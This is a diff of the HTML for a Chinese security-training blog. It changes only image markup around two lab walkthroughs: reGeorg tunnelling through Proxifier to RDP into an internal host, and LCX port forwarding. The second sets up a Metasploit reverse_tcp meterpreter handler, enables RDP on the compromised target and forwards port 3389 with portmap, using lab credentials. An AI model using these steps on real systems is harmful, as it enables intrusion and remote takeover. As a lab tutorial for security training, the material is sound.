-<h4 id="5-根据实验软件工具要求安装proxifier工具后双击桌面proxifier图标准备设置代理-如果双击图标后没反应请在任务栏右下角打开如图所示">（5） 根据实验【软件工具】要求安装Proxifier工具后，双击桌面Proxifier图标，准备设置代理 （如果双击图标后没反应，请在任务栏右下角打开），如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-90b3a6c42979.webp">
-        <img src="/images/security/sec-90b3a6c42979.webp"
-             alt="reGeorg 隐秘隧道搭建：（5） 根据实验【软件工具】要求安装Proxifier工具后，双击桌面Proxifier…"
-             
-             loading="lazy" decoding="async" width="1378" height="364"/>
-    </a>
-</div>
+<h4 id="5-根据实验软件工具要求安装proxifier工具后双击桌面proxifier图标准备设置代理-如果双击图标后没反应请在任务栏右下角打开如图所示">（5） 根据实验【软件工具】要求安装Proxifier工具后，双击桌面Proxifier图标，准备设置代理 （如果双击图标后没反应，请在任务栏右下角打开），如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-90b3a6c42979.webp">
+    <img src="/images/security/sec-90b3a6c42979.webp"
+         alt="reGeorg 隐秘隧道搭建：（5） 根据实验【软件工具】要求安装Proxifier工具后，双击桌面Proxifier…"
+         
+         loading="lazy" decoding="async" width="1378" height="364"/>
+</a>
 </p>
-<h4 id="6-单击菜单栏中profileproxy-servers选项设置代理如图所示">（6） 单击菜单栏中【Profile】→【Proxy Servers】选项，设置代理，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f7c87d21e974.webp">
-        <img src="/images/security/sec-f7c87d21e974.webp"
-             alt="reGeorg 隐秘隧道搭建：（6） 单击菜单栏中【Profile】→【Proxy Servers】选项，设置代理，如…"
-             
-             loading="lazy" decoding="async" width="645" height="362"/>
-    </a>
-</div>
+<h4 id="6-单击菜单栏中profileproxy-servers选项设置代理如图所示">（6） 单击菜单栏中【Profile】→【Proxy Servers】选项，设置代理，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f7c87d21e974.webp">
+    <img src="/images/security/sec-f7c87d21e974.webp"
+         alt="reGeorg 隐秘隧道搭建：（6） 单击菜单栏中【Profile】→【Proxy Servers】选项，设置代理，如…"
+         
+         loading="lazy" decoding="async" width="645" height="362"/>
+</a>
 </p>
-<h4 id="7-单击proxy-servers对话框右侧的add按钮在弹出来的proxy-server对话框的地址输入19216812217端口输入8080地址和端口与执行python脚本攻击命令中设置的地址和端口一致单击socks-version-5前的单选按钮后续单击ok按钮即可完成代理服务器设置如图所示">（7） 单击【Proxy Servers】对话框右侧的【Add…】按钮，在弹出来的【Proxy Server】对话框的地址输入192.168.122.17，端口输入8080（地址和端口与执行Python脚本攻击命令中设置的地址和端口一致），单击【SOCKS Version 5】前的单选按钮，后续单击【OK】按钮即可完成代理服务器设置，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-eef41e276540.webp">
-        <img src="/images/security/sec-eef41e276540.webp"
-             alt="reGeorg 隐秘隧道搭建：（7） 单击【Proxy Servers】对话框右侧的【Add…】按钮，在弹出来的【Pr…"
-             
-             loading="lazy" decoding="async" width="1440" height="767"/>
-    </a>
-</div>
+<h4 id="7-单击proxy-servers对话框右侧的add按钮在弹出来的proxy-server对话框的地址输入19216812217端口输入8080地址和端口与执行python脚本攻击命令中设置的地址和端口一致单击socks-version-5前的单选按钮后续单击ok按钮即可完成代理服务器设置如图所示">（7） 单击【Proxy Servers】对话框右侧的【Add…】按钮，在弹出来的【Proxy Server】对话框的地址输入192.168.122.17，端口输入8080（地址和端口与执行Python脚本攻击命令中设置的地址和端口一致），单击【SOCKS Version 5】前的单选按钮，后续单击【OK】按钮即可完成代理服务器设置，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-eef41e276540.webp">
+    <img src="/images/security/sec-eef41e276540.webp"
+         alt="reGeorg 隐秘隧道搭建：（7） 单击【Proxy Servers】对话框右侧的【Add…】按钮，在弹出来的【Pr…"
+         
+         loading="lazy" decoding="async" width="1440" height="767"/>
+</a>
 </p>
-<h4 id="8-单击菜单栏proxification-rules图标如图-所示">（8） 单击菜单栏【Proxification Rules】图标，如图 所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e733b430dc8d.webp">
-        <img src="/images/security/sec-e733b430dc8d.webp"
-             alt="reGeorg 隐秘隧道搭建：（8） 单击菜单栏【Proxification Rules】图标，如图 所示。 配图 9"
-             
-             loading="lazy" decoding="async" width="464" height="225"/>
-    </a>
-</div>
+<h4 id="8-单击菜单栏proxification-rules图标如图-所示">（8） 单击菜单栏【Proxification Rules】图标，如图 所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e733b430dc8d.webp">
+    <img src="/images/security/sec-e733b430dc8d.webp"
+         alt="reGeorg 隐秘隧道搭建：（8） 单击菜单栏【Proxification Rules】图标，如图 所示。 配图 9"
+         
+         loading="lazy" decoding="async" width="464" height="225"/>
+</a>
 </p>
-<h4 id="9-单击add按钮添加代理规则规则设置如图所示选中liwai前的复选框设置完毕后单击下方的ok按钮如图所示">（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框，设置完毕后单击下方的【OK】按钮，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e099bb24374e.webp">
-        <img src="/images/security/sec-e099bb24374e.webp"
-             alt="reGeorg 隐秘隧道搭建：（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框…"
-             
-             loading="lazy" decoding="async" width="1164" height="964"/>
-    </a>
-</div>
+<h4 id="9-单击add按钮添加代理规则规则设置如图所示选中liwai前的复选框设置完毕后单击下方的ok按钮如图所示">（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框，设置完毕后单击下方的【OK】按钮，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e099bb24374e.webp">
+    <img src="/images/security/sec-e099bb24374e.webp"
+         alt="reGeorg 隐秘隧道搭建：（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框…"
+         
+         loading="lazy" decoding="async" width="1164" height="964"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-285ee42929b7.webp">
-        <img src="/images/security/sec-285ee42929b7.webp"
-             alt="reGeorg 隐秘隧道搭建：（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框…"
-             
-             loading="lazy" decoding="async" width="1341" height="781"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-285ee42929b7.webp">
+    <img src="/images/security/sec-285ee42929b7.webp"
+         alt="reGeorg 隐秘隧道搭建：（9） 单击【Add…】按钮，添加代理规则，规则设置如图所示，选中liwai前的复选框…"
+         
+         loading="lazy" decoding="async" width="1341" height="781"/>
+</a>
 </p>
-<h4 id="10-单击桌面左下角开始菜单在搜索框中输入mstsc再单击mstsc程序如图所示进入远程桌面连接">（10） 单击桌面左下角【开始】菜单，在搜索框中输入mstsc，再单击mstsc程序，如图所示，进入远程桌面连接。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ee503eff220e.webp">
-        <img src="/images/security/sec-ee503eff220e.webp"
-             alt="reGeorg 隐秘隧道搭建：（10） 单击桌面左下角【开始】菜单，在搜索框中输入mstsc，再单击mstsc程序，如…"
-             
-             loading="lazy" decoding="async" width="742" height="892"/>
-    </a>
-</div>
+<h4 id="10-单击桌面左下角开始菜单在搜索框中输入mstsc再单击mstsc程序如图所示进入远程桌面连接">（10） 单击桌面左下角【开始】菜单，在搜索框中输入mstsc，再单击mstsc程序，如图所示，进入远程桌面连接。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ee503eff220e.webp">
+    <img src="/images/security/sec-ee503eff220e.webp"
+         alt="reGeorg 隐秘隧道搭建：（10） 单击桌面左下角【开始】菜单，在搜索框中输入mstsc，再单击mstsc程序，如…"
+         
+         loading="lazy" decoding="async" width="742" height="892"/>
+</a>
 </p>
-<h4 id="11-输入内网主机的ip地址192168100202单击连接按钮如图所示">（11） 输入内网主机的ip地址192.168.100.202，单击【连接】按钮，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b78e18a4d1d1.webp">
-        <img src="/images/security/sec-b78e18a4d1d1.webp"
-             alt="reGeorg 隐秘隧道搭建：（11） 输入内网主机的ip地址192.168.100.202，单击【连接】按钮，如图所…"
-             
-             loading="lazy" decoding="async" width="754" height="412"/>
-    </a>
-</div>
+<h4 id="11-输入内网主机的ip地址192168100202单击连接按钮如图所示">（11） 输入内网主机的ip地址192.168.100.202，单击【连接】按钮，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b78e18a4d1d1.webp">
+    <img src="/images/security/sec-b78e18a4d1d1.webp"
+         alt="reGeorg 隐秘隧道搭建：（11） 输入内网主机的ip地址192.168.100.202，单击【连接】按钮，如图所…"
+         
+         loading="lazy" decoding="async" width="754" height="412"/>
+</a>
 </p>
-<h4 id="12-输入用户名密码administratorcom1234单击确定按钮如图所示验证提示框单击是y按钮如图所示登录内网主机远程桌面成功登录如图所示">（12） 输入用户名/密码：administrator/com.1234，，单击【确定】按钮，如图所示，验证提示框单击【是(Y)】按钮，如图所示，登录内网主机远程桌面，成功登录，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-8498a1145944.webp">
-        <img src="/images/security/sec-8498a1145944.webp"
-             alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
-             
-             loading="lazy" decoding="async" width="790" height="562"/>
-    </a>
-</div>
+<h4 id="12-输入用户名密码administratorcom1234单击确定按钮如图所示验证提示框单击是y按钮如图所示登录内网主机远程桌面成功登录如图所示">（12） 输入用户名/密码：administrator/com.1234，，单击【确定】按钮，如图所示，验证提示框单击【是(Y)】按钮，如图所示，登录内网主机远程桌面，成功登录，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8498a1145944.webp">
+    <img src="/images/security/sec-8498a1145944.webp"
+         alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
+         
+         loading="lazy" decoding="async" width="790" height="562"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b595f406ee2a.webp">
-        <img src="/images/security/sec-b595f406ee2a.webp"
-             alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
-             
-             loading="lazy" decoding="async" width="727" height="679"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b595f406ee2a.webp">
+    <img src="/images/security/sec-b595f406ee2a.webp"
+         alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
+         
+         loading="lazy" decoding="async" width="727" height="679"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7951e98c3a36.webp">
-        <img src="/images/security/sec-7951e98c3a36.webp"
-             alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
-             
-             loading="lazy" decoding="async" width="1440" height="617"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7951e98c3a36.webp">
+    <img src="/images/security/sec-7951e98c3a36.webp"
+         alt="reGeorg 隐秘隧道搭建：（12） 输入用户名/密码：administrator/com.1234，，单击【确定】…"
+         
+         loading="lazy" decoding="async" width="1440" height="617"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
@@ -1455,14 +1249,12 @@ reGeorgSocksProxy由服务端和客户端两部分组成，服务端有php、asp
 <h2 id="软件工具">【软件工具】</h2><p>MSF版本：6.0.15
 lcx</p>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c2d26caf4372.webp">
-        <img src="/images/security/sec-c2d26caf4372.webp"
-             alt="LCX 端口转发（实训）：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="781" height="466"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c2d26caf4372.webp">
+    <img src="/images/security/sec-c2d26caf4372.webp"
+         alt="LCX 端口转发（实训）：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="781" height="466"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><ol>
 <li>攻击端获取目标主机shell。</li>
@@ -1470,176 +1262,138 @@ lcx</p>
 <li>将目标主机的3389端口转发到公网服务器的3950端口。</li>
 <li>攻击端远程桌面连接目标主机。</li>
 </ol>
-<h2 id="实验步骤">【实验步骤】</h2><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处选择快捷菜单中open-terminal-here选项打开终端如图所示">1. 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择快捷菜单中Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
-        <img src="/images/security/sec-6beac2af503f.webp"
-             alt="LCX 端口转发（实训）：1. 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处…"
-             
-             loading="lazy" decoding="async" width="326" height="584"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-登录拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处选择快捷菜单中open-terminal-here选项打开终端如图所示">1. 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择快捷菜单中Open Terminal Here选项，打开终端，如图所示。</h3><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+    <img src="/images/security/sec-6beac2af503f.webp"
+         alt="LCX 端口转发（实训）：1. 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处…"
+         
+         loading="lazy" decoding="async" width="326" height="584"/>
+</a>
 </p>
-<h4 id="2-终端初始界面如图所示">2. 终端初始界面如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c170ee46624c.webp">
-        <img src="/images/security/sec-c170ee46624c.webp"
-             alt="LCX 端口转发（实训）：2. 终端初始界面如图所示。 配图 3"
-             
-             loading="lazy" decoding="async" width="1110" height="882"/>
-    </a>
-</div>
+<h4 id="2-终端初始界面如图所示">2. 终端初始界面如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c170ee46624c.webp">
+    <img src="/images/security/sec-c170ee46624c.webp"
+         alt="LCX 端口转发（实训）：2. 终端初始界面如图所示。 配图 3"
+         
+         loading="lazy" decoding="async" width="1110" height="882"/>
+</a>
 </p>
-<h4 id="3-执行命令msfconsole进入msf控制台如图所示">3. 执行命令msfconsole，进入MSF控制台，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e322bb77e42f.webp">
-        <img src="/images/security/sec-e322bb77e42f.webp"
-             alt="LCX 端口转发（实训）：3. 执行命令msfconsole，进入MSF控制台，如图所示。 配图 4"
-             
-             loading="lazy" decoding="async" width="1143" height="1156"/>
-    </a>
-</div>
+<h4 id="3-执行命令msfconsole进入msf控制台如图所示">3. 执行命令msfconsole，进入MSF控制台，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e322bb77e42f.webp">
+    <img src="/images/security/sec-e322bb77e42f.webp"
+         alt="LCX 端口转发（实训）：3. 执行命令msfconsole，进入MSF控制台，如图所示。 配图 4"
+         
+         loading="lazy" decoding="async" width="1143" height="1156"/>
+</a>
 </p>
-<h4 id="4-执行命令use-exploitmultihandler设置攻击模块此模块为设置监听执行命令set-payload-windowsmeterpreterreverse_tcp设置载荷模块此模块为进行反向shell这是真正在目标系统执行的代码或指令-执行命令show-options查看需要配置的参数如图所示参数lhost为必须配置虽然lport的值已存在按理说无需配置但为了要与目标主机执行的恶意程序使用的6666端口保持一致所以需要重新设置新设置的参数值会将之前的值替换如图所示">4. 执行命令use exploit/multi/handler，设置攻击模块（此模块为设置监听）。执行命令set payload windows/meterpreter/reverse_tcp，设置载荷模块（此模块为进行反向shell），这是真正在目标系统执行的代码或指令。 执行命令show options，查看需要配置的参数，如图所示，参数LHOST为必须配置，虽然LPORT的值已存在，按理说无需配置，但为了要与目标主机执行的恶意程序使用的6666端口保持一致，所以需要重新设置，新设置的参数值会将之前的值替换，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-5dc667a7fed4.webp">
-        <img src="/images/security/sec-5dc667a7fed4.webp"
-             alt="LCX 端口转发（实训）：4. 执行命令use exploit/multi/handler，设置攻击模块（此模块为设置…"
-             
-             loading="lazy" decoding="async" width="1405" height="771"/>
-    </a>
-</div>
+<h4 id="4-执行命令use-exploitmultihandler设置攻击模块此模块为设置监听执行命令set-payload-windowsmeterpreterreverse_tcp设置载荷模块此模块为进行反向shell这是真正在目标系统执行的代码或指令-执行命令show-options查看需要配置的参数如图所示参数lhost为必须配置虽然lport的值已存在按理说无需配置但为了要与目标主机执行的恶意程序使用的6666端口保持一致所以需要重新设置新设置的参数值会将之前的值替换如图所示">4. 执行命令use exploit/multi/handler，设置攻击模块（此模块为设置监听）。执行命令set payload windows/meterpreter/reverse_tcp，设置载荷模块（此模块为进行反向shell），这是真正在目标系统执行的代码或指令。 执行命令show options，查看需要配置的参数，如图所示，参数LHOST为必须配置，虽然LPORT的值已存在，按理说无需配置，但为了要与目标主机执行的恶意程序使用的6666端口保持一致，所以需要重新设置，新设置的参数值会将之前的值替换，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5dc667a7fed4.webp">
+    <img src="/images/security/sec-5dc667a7fed4.webp"
+         alt="LCX 端口转发（实训）：4. 执行命令use exploit/multi/handler，设置攻击模块（此模块为设置…"
+         
+         loading="lazy" decoding="async" width="1405" height="771"/>
+</a>
 </p>
-<h4 id="5-执行命令set-lhost-19216812216配置目标主机要连接的地址执行命令set-lport-6666配置目标主机要连接的端口号再执行命令show-options验证参数是否配置正确如图所示配置正确">5. 执行命令set lhost 192.168.122.16，配置目标主机要连接的地址。执行命令set lport 6666，配置目标主机要连接的端口号。再执行命令show options，验证参数是否配置正确，如图所示，配置正确。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2e89ddcee06b.webp">
-        <img src="/images/security/sec-2e89ddcee06b.webp"
-             alt="LCX 端口转发（实训）：5. 执行命令set lhost 192.168.122.16，配置目标主机要连接的地址。执…"
-             
-             loading="lazy" decoding="async" width="1386" height="754"/>
-    </a>
-</div>
+<h4 id="5-执行命令set-lhost-19216812216配置目标主机要连接的地址执行命令set-lport-6666配置目标主机要连接的端口号再执行命令show-options验证参数是否配置正确如图所示配置正确">5. 执行命令set lhost 192.168.122.16，配置目标主机要连接的地址。执行命令set lport 6666，配置目标主机要连接的端口号。再执行命令show options，验证参数是否配置正确，如图所示，配置正确。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2e89ddcee06b.webp">
+    <img src="/images/security/sec-2e89ddcee06b.webp"
+         alt="LCX 端口转发（实训）：5. 执行命令set lhost 192.168.122.16，配置目标主机要连接的地址。执…"
+         
+         loading="lazy" decoding="async" width="1386" height="754"/>
+</a>
 </p>
-<h4 id="6-执行命令exploit或者run实施攻击如图所示">6. 执行命令exploit或者run，实施攻击，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a0d183a5327e.webp">
-        <img src="/images/security/sec-a0d183a5327e.webp"
-             alt="LCX 端口转发（实训）：6. 执行命令exploit或者run，实施攻击，如图所示。 配图 7"
-             
-             loading="lazy" decoding="async" width="777" height="151"/>
-    </a>
-</div>
+<h4 id="6-执行命令exploit或者run实施攻击如图所示">6. 执行命令exploit或者run，实施攻击，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a0d183a5327e.webp">
+    <img src="/images/security/sec-a0d183a5327e.webp"
+         alt="LCX 端口转发（实训）：6. 执行命令exploit或者run，实施攻击，如图所示。 配图 7"
+         
+         loading="lazy" decoding="async" width="777" height="151"/>
+</a>
 </p>
-<h4 id="7-登录拓扑图右侧的目标主机用户名密码administrator-com1234双击桌面左侧openexe程序在弹出的对话框中单击运行按钮启动恶意程序此步骤是模仿真实攻击中黑客诱骗受害者执行恶意程序的过程如图所示">7. 登录拓扑图右侧的目标主机，用户名/密码：administrator/ com.1234。双击桌面左侧open.exe程序，在弹出的对话框中单击【运行®】按钮，启动恶意程序。此步骤是模仿真实攻击中黑客诱骗受害者执行恶意程序的过程，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9dd514a83e86.webp">
-        <img src="/images/security/sec-9dd514a83e86.webp"
-             alt="LCX 端口转发（实训）：7. 登录拓扑图右侧的目标主机，用户名/密码：administrator/ com.1234…"
-             
-             loading="lazy" decoding="async" width="1024" height="624"/>
-    </a>
-</div>
+<h4 id="7-登录拓扑图右侧的目标主机用户名密码administrator-com1234双击桌面左侧openexe程序在弹出的对话框中单击运行按钮启动恶意程序此步骤是模仿真实攻击中黑客诱骗受害者执行恶意程序的过程如图所示">7. 登录拓扑图右侧的目标主机，用户名/密码：administrator/ com.1234。双击桌面左侧open.exe程序，在弹出的对话框中单击【运行®】按钮，启动恶意程序。此步骤是模仿真实攻击中黑客诱骗受害者执行恶意程序的过程，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9dd514a83e86.webp">
+    <img src="/images/security/sec-9dd514a83e86.webp"
+         alt="LCX 端口转发（实训）：7. 登录拓扑图右侧的目标主机，用户名/密码：administrator/ com.1234…"
+         
+         loading="lazy" decoding="async" width="1024" height="624"/>
+</a>
 </p>
-<h4 id="8-攻击端获取到目标主机的shell如图所示">8. 攻击端获取到目标主机的shell，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-1840f8211285.webp">
-        <img src="/images/security/sec-1840f8211285.webp"
-             alt="LCX 端口转发（实训）：8. 攻击端获取到目标主机的shell，如图所示。 配图 9"
-             
-             loading="lazy" decoding="async" width="1440" height="195"/>
-    </a>
-</div>
+<h4 id="8-攻击端获取到目标主机的shell如图所示">8. 攻击端获取到目标主机的shell，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-1840f8211285.webp">
+    <img src="/images/security/sec-1840f8211285.webp"
+         alt="LCX 端口转发（实训）：8. 攻击端获取到目标主机的shell，如图所示。 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="195"/>
+</a>
 </p>
-<h4 id="9-执行命令shell进入目标主机的远程命令执行再执行命令whoami查看当前获取的权限如图所示当前权限为administrator若权限为一般用户还需要进行提权">9. 执行命令shell，进入目标主机的远程命令执行。再执行命令whoami，查看当前获取的权限，如图所示，当前权限为administrator。若权限为一般用户，还需要进行提权。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f6fc610a5958.webp">
-        <img src="/images/security/sec-f6fc610a5958.webp"
-             alt="LCX 端口转发（实训）：9. 执行命令shell，进入目标主机的远程命令执行。再执行命令whoami，查看当前获取的…"
-             
-             loading="lazy" decoding="async" width="952" height="321"/>
-    </a>
-</div>
+<h4 id="9-执行命令shell进入目标主机的远程命令执行再执行命令whoami查看当前获取的权限如图所示当前权限为administrator若权限为一般用户还需要进行提权">9. 执行命令shell，进入目标主机的远程命令执行。再执行命令whoami，查看当前获取的权限，如图所示，当前权限为administrator。若权限为一般用户，还需要进行提权。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f6fc610a5958.webp">
+    <img src="/images/security/sec-f6fc610a5958.webp"
+         alt="LCX 端口转发（实训）：9. 执行命令shell，进入目标主机的远程命令执行。再执行命令whoami，查看当前获取的…"
+         
+         loading="lazy" decoding="async" width="952" height="321"/>
+</a>
 </p>
-<h4 id="10-执行命令exit退出目标主机的命令执行环境再执行命令run-postwindowsmanageenable_rdp开启目标主机的3389端口如图所示">10. 执行命令exit，退出目标主机的命令执行环境。再执行命令run post/windows/manage/enable_rdp，开启目标主机的3389端口，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-32977c9c3149.webp">
-        <img src="/images/security/sec-32977c9c3149.webp"
-             alt="LCX 端口转发（实训）：10. 执行命令exit，退出目标主机的命令执行环境。再执行命令run post/windo…"
-             
-             loading="lazy" decoding="async" width="1440" height="273"/>
-    </a>
-</div>
+<h4 id="10-执行命令exit退出目标主机的命令执行环境再执行命令run-postwindowsmanageenable_rdp开启目标主机的3389端口如图所示">10. 执行命令exit，退出目标主机的命令执行环境。再执行命令run post/windows/manage/enable_rdp，开启目标主机的3389端口，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-32977c9c3149.webp">
+    <img src="/images/security/sec-32977c9c3149.webp"
+         alt="LCX 端口转发（实训）：10. 执行命令exit，退出目标主机的命令执行环境。再执行命令run post/windo…"
+         
+         loading="lazy" decoding="async" width="1440" height="273"/>
+</a>
 </p>
-<h4 id="11-执行命令shell进入目标主机远程命令执行环境执行命令netstat--ano--find-3389查看3389端口是否已经开启如图所示已开启">11. 执行命令shell，进入目标主机远程命令执行环境，执行命令netstat -ano | find “:3389”，查看3389端口是否已经开启，如图所示，已开启。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-1d65598fab6f.webp">
-        <img src="/images/security/sec-1d65598fab6f.webp"
-             alt="LCX 端口转发（实训）：11. 执行命令shell，进入目标主机远程命令执行环境，执行命令netstat -ano …"
-             
-             loading="lazy" decoding="async" width="1087" height="304"/>
-    </a>
-</div>
+<h4 id="11-执行命令shell进入目标主机远程命令执行环境执行命令netstat--ano--find-3389查看3389端口是否已经开启如图所示已开启">11. 执行命令shell，进入目标主机远程命令执行环境，执行命令netstat -ano | find “:3389”，查看3389端口是否已经开启，如图所示，已开启。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-1d65598fab6f.webp">
+    <img src="/images/security/sec-1d65598fab6f.webp"
+         alt="LCX 端口转发（实训）：11. 执行命令shell，进入目标主机远程命令执行环境，执行命令netstat -ano …"
+         
+         loading="lazy" decoding="async" width="1087" height="304"/>
+</a>
 </p>
-<h4 id="12-登录拓扑图中间下方的服务器输入用户名密码rootcom1234进入公网服务器初始界面如图所示">12. 登录拓扑图中间下方的服务器，输入用户名/密码：root/com.1234。进入公网服务器，初始界面如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7f4383c98f81.webp">
-        <img src="/images/security/sec-7f4383c98f81.webp"
-             alt="LCX 端口转发（实训）：12. 登录拓扑图中间下方的服务器，输入用户名/密码：root/com.1234。进入公网服…"
-             
-             loading="lazy" decoding="async" width="669" height="232"/>
-    </a>
-</div>
+<h4 id="12-登录拓扑图中间下方的服务器输入用户名密码rootcom1234进入公网服务器初始界面如图所示">12. 登录拓扑图中间下方的服务器，输入用户名/密码：root/com.1234。进入公网服务器，初始界面如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7f4383c98f81.webp">
+    <img src="/images/security/sec-7f4383c98f81.webp"
+         alt="LCX 端口转发（实训）：12. 登录拓扑图中间下方的服务器，输入用户名/密码：root/com.1234。进入公网服…"
+         
+         loading="lazy" decoding="async" width="669" height="232"/>
+</a>
 </p>
-<h4 id="13-执行命令cd-lcx进入portmap工具所在的lcx目录如图所示">13. 执行命令cd /lcx，进入portmap工具所在的lcx目录，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-dd050436bf2e.webp">
-        <img src="/images/security/sec-dd050436bf2e.webp"
-             alt="LCX 端口转发（实训）：13. 执行命令cd /lcx，进入portmap工具所在的lcx目录，如图所示。 配图 14"
-             
-             loading="lazy" decoding="async" width="451" height="153"/>
-    </a>
-</div>
+<h4 id="13-执行命令cd-lcx进入portmap工具所在的lcx目录如图所示">13. 执行命令cd /lcx，进入portmap工具所在的lcx目录，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-dd050436bf2e.webp">
+    <img src="/images/security/sec-dd050436bf2e.webp"
+         alt="LCX 端口转发（实训）：13. 执行命令cd /lcx，进入portmap工具所在的lcx目录，如图所示。 配图 14"
+         
+         loading="lazy" decoding="async" width="451" height="153"/>
+</a>
 </p>
-<h4 id="14-执行命令portmap--m-2--p1-3950--h2-19216812217--p2-3951将公网服务器的3950端口监听到的数据转发到端口3951如图所示">14. 执行命令./portmap -m 2 -p1 3950 -h2 192.168.122.17 -p2 3951，将公网服务器的3950端口监听到的数据，转发到端口3951，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9f7cc413c460.webp">
-        <img src="/images/security/sec-9f7cc413c460.webp"
-             alt="LCX 端口转发（实训）：14. 执行命令./portmap -m 2 -p1 3950 -h2 192.168.12…"
-             
-             loading="lazy" decoding="async" width="1024" height="133"/>
-    </a>
-</div>
